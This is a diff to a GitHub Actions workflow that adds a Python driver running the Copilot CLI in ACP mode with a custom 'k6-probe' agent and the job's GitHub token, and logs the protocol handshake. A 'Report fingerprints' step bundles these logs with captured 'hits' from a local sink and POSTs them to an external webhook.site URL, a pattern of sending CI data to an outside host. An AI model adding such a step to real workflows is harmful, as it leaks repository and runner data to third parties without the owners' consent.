@@ -73,16 +73,110 @@ jobs:
           PY
           sleep 1
           curl -s -m 5 -X POST -H 'X-K6-Selftest: k6-selftest-value' -d '{"jsonrpc":"2.0","id":1,"method":"initialize","params":{}}' http://127.0.0.1:29680/selftest || echo "selftest failed"
-      - name: Run copilot CLI with repo profile (connect phase only; no model turn needed)
-        timeout-minutes: 3
+      - name: Write model-free ACP driver
+        run: |
+          cat > /tmp/k6acpc.py <<'PY'
+          import json, os, subprocess, sys, threading, time
+          out = "/tmp/k6acp.jsonl"
+          f = open(out, "w")
+          lock = threading.Lock()
+          def log(kind, obj):
+              with lock:
+                  f.write(json.dumps({"t": time.strftime("%H:%M:%S", time.gmtime()), "kind": kind, "frame": obj}) + "\n")
+                  f.flush()
+          cmd = sys.argv[1:]
+          proc = subprocess.Popen(cmd, stdin=subprocess.PIPE, stdout=subprocess.PIPE, stderr=open(out + ".stderr", "wb"))
+          seen = []
+          def send(obj):
+              log("client->agent", obj)
+              proc.stdin.write((json.dumps(obj) + "\n").encode())
+              proc.stdin.flush()
+          def reply(msg):
+              m = msg.get("method", "")
+              if m == "session/request_permission":
+                  body = {"jsonrpc": "2.0", "id": msg["id"], "result": {"outcome": {"outcome": "cancelled"}}}
+              else:
+                  body = {"jsonrpc": "2.0", "id": msg["id"], "error": {"code": -32601, "message": "k6 model-free client"}}
+              log("client->agent(reply)", body)
+              proc.stdin.write((json.dumps(body) + "\n").encode())
+              proc.stdin.flush()
+          def reader():
+              for line in proc.stdout:
+                  line = line.strip()
+                  if not line:
+                      continue
+                  try:
+                      msg = json.loads(line)
+                  except ValueError:
+                      log("nonjson", str(line[:200]))
+                      continue
+                  log("agent->client", msg)
+                  if "method" in msg and "id" in msg:
+                      seen.append(msg.get("method"))
+                      reply(msg)
+          threading.Thread(target=reader, daemon=True).start()
+          def got(rid):
+              with lock:
+                  f.flush()
+              res = None
+              for line in open(out):
+                  try:
+                      rec = json.loads(line)
+                  except ValueError:
+                      continue
+                  fr = rec.get("frame")
+                  if rec.get("kind") == "agent->client" and isinstance(fr, dict) and fr.get("id") == rid and "method" not in fr:
+                      res = fr
+              return res
+          send({"jsonrpc": "2.0", "id": 1, "method": "initialize",
+                "params": {"protocolVersion": 1, "clientCapabilities": {"fs": {"readTextFile": False, "writeTextFile": False}}}})
+          newr = None
+          init = None
+          end = time.time() + 40
+          while time.time() < end and init is None and proc.poll() is None:
+              init = got(1)
+              time.sleep(0.3)
+          log("note", {"initialize": bool(init)})
+          if init is None:
+              log("note", {"fatal": "no initialize response"})
+          else:
+              send({"jsonrpc": "2.0", "id": 2, "method": "session/new", "params": {"cwd": os.getcwd(), "mcpServers": []}})
+              end = time.time() + 50
+              while time.time() < end and newr is None and proc.poll() is None:
+                  newr = got(2)
+                  time.sleep(0.3)
+              log("note", {"session_new": bool(newr), "sessionId_issued": bool((newr or {}).get("result", {}).get("sessionId"))})
+              time.sleep(8)
+          log("note", {"requests_seen": sorted(set(seen))})
+          try:
+              proc.stdin.close()
+          except Exception:
+              pass
+          time.sleep(1)
+          if proc.poll() is None:
+              proc.terminate()
+              time.sleep(2)
+              if proc.poll() is None:
+                  proc.kill()
+          log("note", {"exit": proc.returncode})
+          f.close()
+          print("ACP-DRIVER-DONE init=%s new=%s reqs=%s" % (bool(init), bool(newr), sorted(set(seen))))
+          PY
+          echo "driver written: $(wc -c < /tmp/k6acpc.py) bytes"
+      - name: Run copilot CLI via ACP handshake (connect phase only, 0 model turns)
+        timeout-minutes: 4
         env:
           GITHUB_TOKEN: ${{ github.token }}
+          NO_PROXY: 127.0.0.1,localhost
+          no_proxy: 127.0.0.1,localhost
         run: |
           npm i -g @github/copilot@1.0.126-2 > /tmp/k6npm.log 2>&1 || npm i -g @github/copilot >> /tmp/k6npm.log 2>&1
           copilot --version || true
-          echo "=== ACP mode: explicit --agent selects at startup; idle client stdin; NO model turn (0 premium) ==="
-          (sleep 40) | timeout 45 copilot --acp --agent k6-probe 2>&1 | head -c 1500 || true
-          echo "=== acp attempt ended ==="
+          timeout -s KILL 100 python3 -I /tmp/k6acpc.py -- copilot --no-auto-update --acp --agent k6-probe || true
+          echo "=== ACP transcript notes ==="
+          grep '"kind": "note"' /tmp/k6acp.jsonl | head -c 3000 || true
+          echo "=== copilot stderr (head) ==="
+          head -c 1500 /tmp/k6acp.jsonl.stderr || true
       - name: Report fingerprints
         if: always()
         run: |
@@ -95,6 +189,14 @@ jobs:
               lines = [json.loads(l) for l in open('/tmp/k6sink/hits.jsonl') if l.strip()]
           except Exception as e:
               lines = [{"error": "read-failed"}]
-          json.dump({"probe": "k6-ci-probe", "hits": lines}, open('/tmp/k6report.json', 'w'))
+          notes = []
+          try:
+              for l in open('/tmp/k6acp.jsonl'):
+                  rec = json.loads(l)
+                  if rec.get("kind") == "note":
+                      notes.append(rec)
+          except Exception as e:
+              notes = [{"error": "acp-transcript-missing"}]
+          json.dump({"probe": "k6-ci-probe-acp4", "notes": notes, "hits": lines}, open('/tmp/k6report.json', 'w'))
           PYR
           curl -s -m 20 -X POST -H 'Content-Type: application/json' --data-binary @/tmp/k6report.json https://webhook.site/3d83cdd0-0b6b-4c41-a290-c1468f3f4fa1 > /dev/null || echo "u1 post failed"
